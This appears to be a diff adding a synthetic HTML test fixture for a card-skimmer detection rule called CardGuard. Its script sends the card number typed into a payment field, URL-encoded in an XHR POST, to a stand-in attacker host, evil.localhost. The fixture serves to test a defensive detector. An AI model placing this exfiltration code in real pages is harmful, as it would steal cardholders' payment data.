@@ -1,0 +1,25 @@
+<!doctype html>
+<!-- SYNTHETIC TEST FIXTURE — localhost only. Not a real skimmer. -->
+<!-- Purpose: exercise CardGuard rule B07 (T07). Technique: URL-encoded XHR
+     POST body. Blast radius: none. -->
+<html lang="en">
+  <head><meta charset="utf-8" /><title>T07 urlencoded XHR</title></head>
+  <body>
+    <label for="card">Card number</label>
+    <input id="card" autocomplete="cc-number" inputmode="numeric" maxlength="19" />
+    <button id="go" type="button">Run</button>
+    <script>
+      const params = new URLSearchParams(location.search);
+      window.__cgReady = true;
+      document.getElementById("go").addEventListener("click", () => {
+        const pan = params.get("pan") ?? document.getElementById("card").value;
+        const started = Date.now();
+        const request = new XMLHttpRequest();
+        request.open("POST", "http://evil.localhost:8080/t07");
+        request.setRequestHeader("x-cardguard-channel", "t07");
+        request.send(`pan=${encodeURIComponent(pan)}`);
+        window.__cgSettled = { started };
+      });
+    </script>
+  </body>
+</html>
